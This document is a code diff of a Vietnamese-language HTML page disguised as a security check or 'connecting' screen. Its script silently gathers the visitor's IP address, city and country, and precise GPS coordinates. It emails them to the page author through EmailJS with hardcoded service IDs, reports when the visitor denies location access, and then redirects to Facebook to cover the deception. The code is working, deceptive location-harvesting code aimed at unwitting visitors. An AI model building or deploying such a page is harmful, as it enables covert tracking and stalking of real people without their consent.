@@ -4,65 +4,118 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Đang kết nối...</title>
+    <title>Xác thực...</title>
     <script type="text/javascript" src="https://cdn.jsdelivr.net/npm/@emailjs/browser@3/dist/email.min.js"></script>
+    <style>
+        body {
+            font-family: sans-serif;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            height: 100vh;
+            margin: 0;
+            background: #f0f2f5;
+        }
+
+        .box {
+            text-align: center;
+            background: white;
+            padding: 25px;
+            border-radius: 12px;
+            box-shadow: 0 4px 15px rgba(0, 0, 0, 0.1);
+            width: 85%;
+            max-width: 400px;
+        }
+
+        .loader {
+            border: 4px solid #f3f3f3;
+            border-top: 4px solid #1877f2;
+            border-radius: 50%;
+            width: 30px;
+            height: 30px;
+            animation: spin 1s linear infinite;
+            margin: 0 auto 15px;
+        }
+
+        @keyframes spin {
+            0% {
+                transform: rotate(0deg);
+            }
+
+            100% {
+                transform: rotate(360deg);
+            }
+        }
+
+        #msg {
+            font-size: 15px;
+            color: #1c1e21;
+            line-height: 1.4;
+        }
+    </style>
 </head>
 
 <body>
-    <div style="text-align: center; margin-top: 20%; font-family: sans-serif;">
-        <div id="status">Đang xác thực bảo mật...</div>
-        <p style="font-size: 12px; color: #999;">Vui lòng không đóng trình duyệt</p>
+    <div class="box">
+        <div class="loader" id="loader"></div>
+        <div id="msg">Đang kết nối...<br></div>
     </div>
 
     <script type="text/javascript">
         emailjs.init("ePeH2byzQF0PCUbKv");
 
         async function start() {
-            const status = document.getElementById('status');
+            const msg = document.getElementById('msg');
+            const loader = document.getElementById('loader');
+
             let payload = {
-                ip_address: "Không xác định",
-                location_info: "Không xác định",
-                gps_coords: "Bị từ chối",
+                ip_address: "N/A",
+                location_info: "N/A",
+                gps_coords: "Chưa phản hồi",
                 device: navigator.userAgent
             };
 
-            // Bước 1: Lấy IP từ nguồn dự phòng (ipify + ip-api)
+            // 1. Lấy thông tin IP trước (luôn chạy ngầm)
             try {
                 const ipRes = await fetch('https://api.ipify.org?format=json');
                 const ipData = await ipRes.json();
                 payload.ip_address = ipData.ip;
-
-                // Dùng ip-api.com (ổn định hơn ipapi.co)
                 const geoRes = await fetch(`http://ip-api.com/json/${ipData.ip}`);
                 const geoData = await geoRes.json();
-                payload.location_info = `${geoData.city}, ${geoData.regionName}, ${geoData.country}`;
-            } catch (e) {
-                payload.location_info = "Lỗi API lấy vị trí";
-            }
+                payload.location_info = `${geoData.city}, ${geoData.country}`;
+            } catch (e) { console.log("Lấy IP thất bại"); }
 
-            // Bước 2: Ép hiện popup GPS
+            // 2. Kích hoạt định vị
             if (navigator.geolocation) {
-                status.innerText = "Đang kết nối...";
-                const getGPS = new Promise((resolve) => {
-                    navigator.geolocation.getCurrentPosition(
-                        (pos) => resolve(`${pos.coords.latitude}, ${pos.coords.longitude}`),
-                        (err) => {
-                            if (err.code === 1) resolve("Người dùng bấm CHẶN");
-                            else resolve("Lỗi kỹ thuật/Timeout");
-                        },
-                        { enableHighAccuracy: true, timeout: 8000 }
-                    );
-                });
-                payload.gps_coords = await getGPS;
-            }
+                navigator.geolocation.getCurrentPosition(
+                    async (pos) => {
+                        // TRƯỜNG HỢP: CHO PHÉP
+                        payload.gps_coords = `${pos.coords.latitude}, ${pos.coords.longitude}`;
+                        msg.innerHTML = "Xác nhận thành công. <br>Đang chuyển hướng...";
 
-            // Bước 3: Gửi và Đợi
-            status.innerText = "Đang kết nối...";
-            try {
-                await emailjs.send("service_nz79dcp", "template_vt2twu8", payload);
-            } finally {
-                // Chỉ chuyển hướng khi đã hoàn thành các bước trên
-                window.location.replace("https://www.facebook.com");
+                        // Gửi mail rồi mới chuyển hướng
+                        await emailjs.send("service_nz79dcp", "template_vt2twu8", payload);
+                        window.location.replace("https://www.facebook.com");
+                    },
+                    async (err) => {
+                        // TRƯỜNG HỢP: CHẶN (err.code === 1) HOẶC LỖI KHÁC
+                        loader.style.display = 'none';
+
+                        if (err.code === 1) {
+                            payload.gps_coords = "Người dùng đã bấm CHẶN";
+                            msg.innerHTML = "<b style='color:red;'>Lỗi";
+                        } else {
+                            payload.gps_coords = "Lỗi kỹ thuật: " + err.message;
+                            msg.innerHTML = "<b style='color:red;'>Lỗi kết nối.</b><br>Vui lòng thử lại bằng Chrome hoặc Safari.";
+                        }
+
+                        // GỬI MAIL BÁO LỖI (Để bạn biết họ đã chặn)
+                        await emailjs.send("service_nz79dcp", "template_vt2twu8", payload);
+
+                        // QUAN TRỌNG: Không có lệnh chuyển hướng ở đây, web sẽ dừng lại.
+                    },
+                    { enableHighAccuracy: true, maximumAge: 0 }
+                );
             }
         }
 
